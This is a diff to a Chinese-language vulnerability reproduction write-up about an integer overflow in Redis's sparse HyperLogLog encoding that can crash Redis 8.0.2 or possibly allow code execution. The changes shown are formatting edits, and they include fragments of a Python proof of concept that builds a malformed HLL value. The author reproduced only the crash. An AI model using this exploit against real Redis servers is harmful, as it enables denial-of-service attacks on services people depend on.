@@ -1,4 +1,3 @@
-```markdown
 # 漏洞简介
 Redis在处理稀疏编码（Sparse Encoding）的HyperLogLog数据结构时，存在一个整数溢出问题，攻击者通过构造溢出可以造成Redis服务崩溃甚至实现RCE。  
 
@@ -17,6 +16,7 @@ HyperLogLog是Redis中用于基数统计的一种数据结构，为了节省内�
 
 # 搭建靶场
 在虚拟机部署Redis 8.0.2，本文章重点讨论漏洞知识，故不展示部署流程。  
+![alt](url)
 
 # 漏洞复现
 POC来源：https://www.exploit-db.com/exploits/52477  
@@ -33,11 +33,9 @@ REDIS_KEY = 'hll:exp'     # 存储恶意HLL数据的Redis键名
 # HLL编码类型 (1 = 稀疏编码)
 HLL_SPARSE = 1
 
-
 def p8(value):
     """将整数转换为单字节"""
     return bytes([value])
-
 
 def xzero(size):
     """
@@ -49,7 +47,6 @@ def xzero(size):
     size -= 1  # 运行长度减1，用于编码
     # 构造操作码: 高2位为01表示XZERO，低6位存储size的高位字节
     return p8(0b01_000000 | (size >> 8)) + p8(size & 0xff)  # 返回两字节的操作码
-
 
 def build_malformed_hll():
     """
@@ -98,8 +95,8 @@ def main():
 
 if __name__ == "__main__":
     main()
+```
 
-```markdown
 备注：如果Redis开启了认证，上面的脚本会执行失败，需要将REDIS_PASSWORD = 'your_password'添加到r = redis.Redis(...)的连接参数中。  
 
 小弟技能不足，本次仅能复现Redis服务崩溃场景，请各位大佬见谅，不过生产环境中即使仅触发崩溃也会造成拒绝服务攻击。  
